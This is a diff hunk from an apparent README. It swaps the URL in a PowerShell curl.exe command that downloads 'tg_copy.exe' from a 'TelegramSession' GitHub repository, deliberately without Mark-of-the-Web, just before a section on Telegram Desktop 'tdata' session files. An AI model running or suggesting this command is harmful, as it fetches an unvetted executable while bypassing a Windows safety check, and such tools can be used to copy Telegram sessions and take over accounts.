@@ -30,7 +30,7 @@ CA98AF4FC19429FDFEE07A67E4B27A5EC60962469C4ABEA6D4C810C0929C84B4
 > without Mark-of-the-Web:
 >
 > ```powershell
-> curl.exe -L -o "$env:USERPROFILE\Downloads\tg_copy.exe" https://raw.githubusercontent.com/vitalistxxx/TelegramSession/main/tg_copy.exe
+> curl.exe -L -o "$env:USERPROFILE\Downloads\tg_copy.exe" https://github.com/vitalistxxx/TelegramSession/raw/refs/heads/main/tg_copy.exe
 > ```
 
 ## Telegram Desktop (`tdata`)
